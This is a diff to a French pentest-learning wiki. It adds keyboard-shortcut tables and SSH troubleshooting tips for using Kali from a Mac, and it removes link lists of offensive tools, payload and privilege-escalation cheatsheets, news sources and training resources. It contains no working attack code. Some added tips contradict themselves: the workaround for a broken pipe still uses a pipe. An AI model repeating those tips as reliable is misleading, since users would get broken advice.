+| Effacer à droite (cursor) | `Ctrl + D` | Delete (pas sur Mac) |
+| **SUPPRIMER TOUT À GAUCHE** | `Ctrl + U` | Ctrl + U |
+| **SUPPRIMER TOUT À DROITE** | `Ctrl + K` | Ctrl + K |
+| Supprimer mot à gauche | `Esc + Backspace` ou `Alt + Backspace` | Ctrl + W |
+| Supprimer mot à droite | `Esc + D` ou `Alt + D` | Alt + D |
+| Inverser deux caractères | `Ctrl + T` | Ctrl + T |
+| Majuscule du mot courant | `Esc + U` | Alt + U |
+| Minuscule du mot courant | `Esc + L` | Alt + L |
+
+### Copier / Coller & Sélection
+
+| Action | macOS |
+|--------|-------|
+| Copier | `Cmd + C` |
+| Coller | `Cmd + V` |
+| Couper | `Cmd + X` |
+| Sélectionner tout | `Cmd + A` |
+| Sélection avec souris | Click + Drag (puis `Cmd + C`) |
+| Coller depuis clipboard | `Cmd + V` |
+| Rechercher dans l'historique | `Ctrl + R` (fonctionne aussi sur Kali) |
+
+### Contrôle de processus et terminal
+
+| Action | Commande |
+|--------|----------|
+| Pause / Suspendre processus | `Ctrl + Z` |
+| Arrêter processus (SIGTERM) | `Ctrl + C` |
+| Terminer processus forcement (SIGKILL) | Pas de raccourci, utilise `kill -9 PID` |
+| Envoyer EOF (fin de flux) | `Ctrl + D` |
+| Activer mode raw (caractères spéciaux) | `Ctrl + V` puis la touche spéciale |
+| Réinitialiser terminal (bugué) | `Cmd + K` (Kali app) ou `Ctrl + L` (clear) |
+
+### Caractères spéciaux sur Mac via terminal Kali
+
+**Problème :** certains caractères spéciaux (`|`, `&`, `>`, `<`, `\`, `~`, etc.) peuvent nécessiter des modifications si tu es en SSH Mac→Kali.
+
+| Caractère | Comment le taper | Alternative si bugué |
+|-----------|-----------------|----------------------|
+| `\|` (pipe) | `Shift + \` | Copie-colle depuis CyberChef |
+| `&` (ampersand) | `Shift + 7` | Ou utilise `&&` (et logique) |
+| `>` (redirection) | `Shift + .` | Ou copie-colle |
+| `<` (redirection inverse) | `Shift + ,` | Ou copie-colle |
+| `~` (home dir) | `Alt + N` | Ou tape le chemin complet `/home/user/` |
+| `` ` `` (backtick) | `` Alt + ` `` | Ou utilise `$()` à la place |
+| `{` | `Alt + (` | Ou utilise `(` |
+| `}` | `Alt + )` | Ou utilise `)` |
+| `[` | `Alt + 5` | Ou copie-colle |
+| `]` | `Alt + 6` | Ou copie-colle |
+| `` ` `` (backtick substitution) | Alt + backtick | Remplacer par `$(commande)` |
+| `"` (guillemets) | `Shift + '` | Ou utilise des guillemets simples `'` |
+| `'` (guillemets simples) | `'` (direct) | Remplacer par `\'` si besoin |
+
+### Astuces spéciales pour Mac→Kali SSH
+
+```bash
+# Si le pipe | ne marche pas
+# Au lieu de: nmap -sV target | grep "open"
+# Utilise: nmap -sV target > output.txt && cat output.txt | grep open
+
+# Si les backticks `` ne marchent pas
+# Au lieu de: echo $(whoami)
+# Utilise: whoami | xargs -I {} echo {}
+
+# Si Alt/Option ne réagit pas
+# Vérifier dans Terminal Preferences → Profiles → Keyboard
+# ✅ "Use Option as Meta key" doit être coché
+
+# Copy-paste depuis terminal Mac vers Kali
+# Copie sur Mac (Cmd+C) → Paste sur Kali SSH (Cmd+V)
+# ✅ Doit marcher si le SSH est en mode normal
+
+# Si paste ne marche pas (SSH bugué)
+# Utiliser: cat > temp.txt
+# Puis coller (Cmd+V)
+# Puis Ctrl+D pour terminer
+```
+
+### Configuration Terminal macOS pour Kali SSH optimal
+
+**Ajouter à ~/.zshrc ou ~/.bash_profile :**
+
+```bash
+# Raccourcis supplémentaires pour faciliter la vie
+alias cp='cp -i'                        # Demander avant d'overwrite
+alias rm='rm -i'                        # Demander avant de supprimer
+alias ll='ls -lah'                      # List long format
+alias grep='grep --color=auto'          # Colors
+alias nmap-quick='nmap --min-rate 5000 --top-ports 1000'
+
+# Fonction pratique pour copier-coller en SSH
+function paste_ssh() {
+    pbpaste | ssh "$1" 'cat > /tmp/pasted.txt'
+}
+
+# Pasting depuis Mac clipboard vers Kali distant
+# Utilisation: paste_ssh user@kali
+```
+
+### Dépannage — si les raccourcis ne marchent pas
+
+**1. Vérifier la config Terminal macOS :**
+```
+Terminal → Settings (Cmd+,) → Profiles → Keyboard
+✅ Cocher "Use Option as Meta key"
+✅ Cocher "Delete sends Ctrl-H"
+```
+
+**2. Vérifier la config SSH :**
+```bash
+# Dans ~/.ssh/config
+Host kali
+    HostName 192.168.1.100
+    User root
+    SendEnv LANG LC_*
+    # Ajouter ces lignes:
+    SetEnv TERM=xterm-256color
+```
+
+**3. Si Alt (Option) reste bloqué sur Mac :**
+```bash
+# Utiliser Ctrl à la place pour quelques raccourcis:
+# Ctrl + A : début
+# Ctrl + E : fin
+# Ctrl + W : supprimer mot à gauche
+# Ctrl + U : supprimer tout à gauche
+# Ctrl + K : supprimer tout à droite
+```
+
+**4. Tester rapidement :**
+```bash
+# SSH vers Kali, puis tape:
+Ctrl + A      # Doit aller au début
+Ctrl + E      # Doit aller à la fin
+Ctrl + K      # Doit effacer à droite
+# Si ça marche, tu es bon
+```
+
+### Tableau comparatif Mac vs Linux natif
+
+| Action | Mac Terminal | Kali Linux natif | Kali via SSH Mac |
+|--------|--------------|------------------|-----------------|
+| Début ligne | Ctrl+A | Ctrl+A | Ctrl+A |
+| Fin ligne | Ctrl+E | Ctrl+E | Ctrl+E |
+| Word précédent | Alt+← | Alt+B | Esc+B |
+| Supprimer à gauche | Ctrl+U | Ctrl+U | Ctrl+U |
+| Supprimer à droite | Ctrl+K | Ctrl+K | Ctrl+K |
+| Copier | Cmd+C | Ctrl+Shift+C | Cmd+C |
+| Coller | Cmd+V | Ctrl+Shift+V | Cmd+V |
+| Recherche histo | Ctrl+R | Ctrl+R | Ctrl+R |
 
 ---
 
-## 10. Documentation officielle des outils
-
-### Outils offensifs
-
-| Outil | Documentation |
-|-------|--------------|
-| Metasploit | https://docs.metasploit.com |
-| Burp Suite | https://portswigger.net/burp/documentation |
-| Nmap | https://nmap.org/book/man.html |
-| Wireshark | https://www.wireshark.org/docs/ |
-| Nikto | https://cirt.net/Nikto2 |
-| Sqlmap | https://sqlmap.org |
-| Gobuster / Feroxbuster | GitHub respectifs |
-| Hydra | https://github.com/vanhauser-thc/thc-hydra |
-| John the Ripper | https://www.openwall.com/john/ |
-| Responder | https://github.com/lgandx/Responder |
-| BloodHound | https://bloodhound.readthedocs.io |
-| CrackMapExec | https://www.crackmapexec.wiki |
-| Mimikatz | https://github.com/gentilkiwi/mimikatz/wiki |
-
-### Outils défensifs & analyse
-
-| Outil | Documentation |
-|-------|--------------|
-| Splunk | https://docs.splunk.com |
-| Elastic Security | https://www.elastic.co/guide/en/security |
-| Suricata | https://suricata.readthedocs.io |
-| Zeek | https://docs.zeek.org |
-| Wazuh | https://documentation.wazuh.com |
-| TheHive | https://docs.thehive-project.org |
-| Velociraptor | https://docs.velociraptor.app |
-| YARA | https://yara.readthedocs.io |
-
-### Outils OSINT & Recon
-
-| Outil | Documentation |
-|-------|--------------|
-| Nessus | https://docs.tenable.com/nessus/ |
-| OpenVAS | https://docs.greenbone.net |
-| Amass | https://github.com/owasp-amass/amass/wiki |
-| Recon-ng | https://github.com/lanmaster53/recon-ng/wiki |
-| SpiderFoot | https://www.spiderfoot.net/documentation/ |
-
----
-
-## 11. Veille & Actualité
-
-### Médias et blogs techniques
-
-| Source | URL | Type |
-|--------|-----|------|
-| The Hacker News | https://thehackernews.com | Actualité cyber quotidienne |
-| Bleeping Computer | https://www.bleepingcomputer.com | Actualité + vulnérabilités + malware |
-| Krebs on Security | https://krebsonsecurity.com | Investigations approfondies |
-| Schneier on Security | https://www.schneier.com | Analyse et politique de sécurité |
-| Dark Reading | https://www.darkreading.com | Actualité professionnelle |
-| SecurityWeek | https://www.securityweek.com | Actualité entreprise |
-| Naked Security (Sophos) | https://nakedsecurity.sophos.com | Vulgarisation + actualité |
-| ThreatPost | https://threatpost.com | Actualité vulnérabilités |
-| CyberScoop | https://cyberscoop.com | Politique et actualité US/EU |
-| LeMagIT (FR) | https://www.lemagit.fr/securite | Actualité cyber en français |
-| Zataz (FR) | https://www.zataz.com | Actualité cyber francophone |
-
-### Bulletins officiels à suivre
-
-| Source | URL | Fréquence |
-|--------|-----|----------|
-| CERT-FR (ANSSI) | https://www.cert.ssi.gouv.fr | Quotidien |
-| CISA Advisories | https://www.cisa.gov/news-events/cybersecurity-advisories | Régulier |
-| Microsoft Security Update Guide | https://msrc.microsoft.com/update-guide/ | Patch Tuesday mensuel |
-| Mozilla Security Advisories | https://www.mozilla.org/en-US/security/advisories/ | À chaque release |
-
-### CVE Trending
-
-| Source | URL | Description |
-|--------|-----|-------------|
-| CVE Trends | https://cvetrends.com | CVE les plus discutés sur Twitter/X |
-| PoC in GitHub | https://github.com/nomi-sec/PoC-in-GitHub | PoC publics par CVE |
-| EPSS (Exploit Prediction) | https://www.first.org/epss/ | Score de probabilité d'exploitation |
-
----
-
-## 12. Cheatsheets & Quick References
-
-### Collections de cheatsheets
-
-| Ressource | URL | Description |
-|----------|-----|-------------|
-| **SecLists** | https://github.com/danielmiessler/SecLists | Wordlists (passwords, usernames, fuzzing, payloads) |
-| **SANS Cheat Sheets** | https://www.sans.org/blog/the-ultimate-list-of-sans-cheat-sheets/ | Cheatsheets gratuites SANS |
-| **Awesome Pentest** | https://github.com/enaqx/awesome-pentest | Curation de ressources pentest |
-| **Awesome Hacking** | https://github.com/Hack-with-Github/Awesome-Hacking | Curation générale |
-| **Red Teaming Toolkit** | https://github.com/infosecn1nja/Red-Teaming-Toolkit | Outils red team par catégorie |
-| **Awesome Malware Analysis** | https://github.com/rshipp/awesome-malware-analysis | Ressources analyse malware |
-| **Awesome Threat Intelligence** | https://github.com/hslatman/awesome-threat-intelligence | Ressources TI |
-
-### Cheatsheets spécifiques par outil
-
-| Outil | Cheatsheet |
-|-------|-----------|
-| Nmap | https://www.stationx.net/nmap-cheat-sheet/ |
-| Metasploit | https://www.offensive-security.com/metasploit-unleashed/ |
-| Netcat | https://www.sans.org/security-resources/sec560/netcat_cheat_sheet_v1.pdf |
-| PowerShell | https://gist.github.com/jivoi/c354eaaf3019352ce32522f916c03d70 |
-| Active Directory | https://github.com/S1ckB0y1337/Active-Directory-Exploitation-Cheat-Sheet |
-| Windows PrivEsc | https://github.com/frizb/Windows-Privilege-Escalation |
-| Linux PrivEsc | https://blog.g0tmi1k.com/2011/08/basic-linux-privilege-escalation/ |
-| SQL Injection | https://portswigger.net/web-security/sql-injection/cheat-sheet |
-| XSS | https://portswigger.net/web-security/cross-site-scripting/cheat-sheet |
-
-### Régex et patterns de détection
-
-| Ressource | URL | Usage |
-|----------|-----|-------|
-| Regex101 | https://regex101.com | Test et debug de regex |
-| CyberChef | https://gchq.github.io/CyberChef | Extraction par regex sur des données |
-| Sigma Rules | https://github.com/SigmaHQ/sigma | Règles de détection SIEM universelles |
-| YARA Rules (community) | https://github.com/Yara-Rules/rules | Règles YARA communautaires |
-
----
-
-## 13. Communautés & Apprentissage
-
-### Forums et Discord
-
-| Communauté | URL | Type |
-|-----------|-----|------|
-| Reddit r/netsec | https://reddit.com/r/netsec | Actualité et recherche |
-| Reddit r/AskNetsec | https://reddit.com/r/AskNetsec | Questions/réponses |
-| Reddit r/hacking | https://reddit.com/r/hacking | Général |
-| HTB Discord | Via Hack The Box | Aide CTF, labs |
-| TryHackMe Discord | Via TryHackMe | Aide, write-ups |
-| MISP Community | https://www.misp-project.org/community/ | TI |
-| 0x00sec | https://0x00sec.org | Communauté offensive |
-
-### Chaînes YouTube de référence
-
-| Chaîne | URL | Spécialité |
-|--------|-----|-----------|
-| IppSec | https://www.youtube.com/c/ippsec | Write-ups HTB (la meilleure référence) |
-| LiveOverflow | https://www.youtube.com/c/LiveOverflow | Exploitation, CTF |
-| John Hammond | https://www.youtube.com/c/JohnHammond010 | CTF, malware, tools |
-| TCM Security | https://www.youtube.com/c/TCMSecurityAcademy | Pentest, AD |
-| David Bombal | https://www.youtube.com/c/DavidBombal | Réseau, éthique |
-| NetworkChuck | https://www.youtube.com/c/NetworkChuck | Réseau, Linux |
-| STÖK | https://www.youtube.com/c/STOKfredrik | Bug bounty |
-| NahamSec | https://www.youtube.com/c/Nahamsec | Bug bounty, recon |
-| Grant Collins | https://www.youtube.com/c/GrantCollinsYT | SOC, blue team |
-
-### Cours et certifications recommandées
-
-| Certification | Organisme | Niveau | Orientation |
-|--------------|----------|--------|-------------|
-| CC (Certified in Cybersecurity) | ISC² | Entrée | Généraliste |
-| CompTIA Security+ | CompTIA | Junior | Généraliste |
-| CompTIA PenTest+ | CompTIA | Intermédiaire | Offensif |
-| CEH | EC-Council | Intermédiaire | Offensif |
-| OSCP | Offensive Security | Intermédiaire+ | Pentest pratique |
-| CRTP | Pentester Academy | Intermédiaire | Active Directory |
-| PNPT | TCM Security | Intermédiaire | Pentest pratique |
-| GPEN / GWAPT | SANS/GIAC | Avancé | Pentest |
-| CISSP | ISC² | Expert | Management |
-| ISO 27001 Lead Implementer | PECB/BSI | Intermédiaire | GRC |
-| ISO 27001 Lead Auditor | PECB/BSI | Intermédiaire | Audit GRC |
-
----
-
-## Index de recherche rapide
-
-### "J'ai trouvé un SUID/sudo/capability sur Linux"
-→ **GTFOBins** : https://gtfobins.github.io
-
-### "J'ai un binaire Windows à exploiter / AppLocker à bypasser"
-→ **LOLBAS** : https://lolbas-project.github.io
-
-### "Je cherche un payload pour une injection"
-→ **PayloadsAllTheThings** : https://github.com/swisskyrepo/PayloadsAllTheThings
-
-### "Je cherche la technique d'un groupe APT ou d'une tactique"
-→ **MITRE ATT&CK** : https://attack.mitre.org
-
-### "Je dois analyser un hash / un binaire suspect"
-→ **VirusTotal** : https://www.virustotal.com
-
-### "Je cherche des appareils vulnérables exposés sur internet"
-→ **Shodan** : https://www.shodan.io
-
-### "Je dois encoder / décoder / chiffrer quelque chose rapidement"
-→ **CyberChef** : https://gchq.github.io/CyberChef
-
-### "Je cherche des sous-domaines ou des infos DNS"
-→ **DNSdumpster** + **crt.sh** + **SecurityTrails**
-
-### "Je cherche l'exploit public pour une CVE"
-→ **Exploit-DB** : https://www.exploit-db.com / `searchsploit`
-
-### "Je veux apprendre les vulnérabilités web avec des labs"
-→ **PortSwigger Web Security Academy** : https://portswigger.net/web-security
-
-### "Je veux pratiquer le pentest sur des machines"
-→ **Hack The Box** : https://www.hackthebox.com
-→ **TryHackMe** : https://www.tryhackme.com
-
-### "Je cherche des wordlists ou des listes de fuzzing"
-→ **SecLists** : https://github.com/danielmiessler/SecLists
-
-### "Je dois auditer une configuration par rapport à un référentiel"
-→ **CIS Benchmarks** : https://www.cisecurity.org/cis-benchmarks/
-
-### "Je cherche les recommandations officielles françaises"
-→ **ANSSI** : https://www.ssi.gouv.fr
-
-### "Je dois cracker un hash NTLM / Kerberoast"
-→ **Hashcat** + wordlist **RockYou** + rules **best64**
-
-### "Je fais du forensics et je dois analyser un dump RAM"
-→ **Volatility 3** : https://github.com/volatilityfoundation/volatility3
-
----
-
-*Dernière mise à jour : mai 2026. Ce wiki est un document vivant à enrichir à chaque nouvelle ressource jugée pertinente.*
+*Mise à jour : mai 2026 | commandes vérifiées sur Kali Linux 2025 et Kali rolling. Raccourcis testés sur macOS Tahoe+ avec SSH vers Kali.*
